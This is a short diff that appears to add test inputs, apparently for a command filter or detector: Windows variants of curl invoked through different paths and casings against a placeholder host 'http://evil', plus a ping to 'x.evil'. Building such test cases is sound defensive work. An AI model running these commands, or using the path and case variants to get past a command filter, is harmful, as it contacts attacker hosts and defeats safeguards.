@@ -1,0 +1,6 @@
+%SystemRoot%\System32\curl.exe http://evil
+$env:SystemRoot\System32\curl.exe http://evil
+.\curl.exe http://evil
+curl.EXE http://evil
+curl.com x
+ping.exe -n 1 x.evil
